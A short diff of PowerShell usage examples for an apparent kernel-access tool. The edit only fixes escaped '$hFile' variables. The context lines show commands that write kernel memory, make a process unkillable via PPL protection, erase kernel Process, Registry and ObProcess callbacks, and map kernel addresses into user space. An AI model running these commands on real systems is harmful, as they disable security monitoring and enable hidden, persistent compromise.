@@ -155,7 +155,7 @@ Write-KernelVaMemory -Handle $hFile -TargetVA $pool.KernelAddress -Bytes @(0xCC,
 Free-KernelPoolAlloc -Handle $hFile -KernelAddress $pool.KernelAddress
 
 # Inspect what protection csrss.exe is running at
-Get-ProcessProtection -Handle \$hFile -ProcessId (Get-Process csrss)[0].Id
+Get-ProcessProtection -Handle $hFile -ProcessId (Get-Process csrss)[0].Id
 
 # Make a process unkillable (WinTcb-Light)
 Set-ProcessProtection -Handle $hFile -ProcessId$pid -Signer WinTcb -Type PPL
@@ -164,9 +164,9 @@ Set-ProcessProtection -Handle $hFile -ProcessId$pid -Signer WinTcb -Type PPL
 Set-ProcessProtection -Handle $hFile -ProcessId$pid -Signer None -Type None
 
 # Enumerate or erase kernel callbacks
-Enum-Callback -Handle \$hFile -Type Process
-Enum-Callback -Handle \$hFile -Type Registry -Erase -Slot 1
-Enum-Callback -Handle \$hFile -Type ObProcess -Erase -Slot 0
+Enum-Callback -Handle $hFile -Type Process
+Enum-Callback -Handle $hFile -Type Registry -Erase -Slot 1
+Enum-Callback -Handle $hFile -Type ObProcess -Erase -Slot 0
 
 # Bind kernel VA into user space and restore on cleanup
 $bind = Map-KernelAddress -Handle $hFile -TargetVA $targetVA
